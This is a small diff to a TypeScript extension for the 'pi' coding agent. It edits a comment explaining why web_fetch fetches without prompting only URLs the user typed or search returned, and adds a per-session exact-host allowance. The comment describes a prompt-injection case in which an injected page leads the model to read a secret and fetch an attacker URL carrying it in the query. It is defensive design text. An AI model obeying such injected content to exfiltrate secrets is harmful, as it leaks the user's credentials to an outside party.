@@ -8,7 +8,8 @@
 // A public URL can still carry data out in its path or query, and pi asks before no
 // tool call: an injected page could make the model read a secret and fetch
 // https://attacker/?d=<secret>. So web_fetch reads without a prompt only a URL the user
-// typed or web_search returned, exactly.
+// typed or web_search returned, exactly. The user can also allow one exact host for the
+// session, which accepts that risk for that host (2026-12-26).
 import type { ExtensionAPI } from "@earendil-works/pi-coding-agent";
 
 import { findUrls } from "./lib/urls.ts";
